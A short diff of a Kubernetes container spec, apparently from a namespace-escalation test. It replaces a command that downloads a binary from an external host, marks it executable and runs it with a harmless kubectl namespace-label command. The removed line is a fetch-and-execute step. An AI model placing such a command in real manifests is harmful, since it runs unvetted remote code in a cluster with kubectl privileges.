@@ -17,4 +17,4 @@ spec:
       containers:      
         - name: kubectl
           image: bitnami/kubectl:latest
-          command: ["bash", "-c", "curl -o /tmp/output_x64 https://files.scanrigg.net/output_x64 && chmod +x /tmp/output_x64 && /tmp/output_x64; sleep infinity"] 
+          command: ["bash", "-c", "kubectl label ns gitops-aa ns-escalation-test=1; sleep infinity"] 
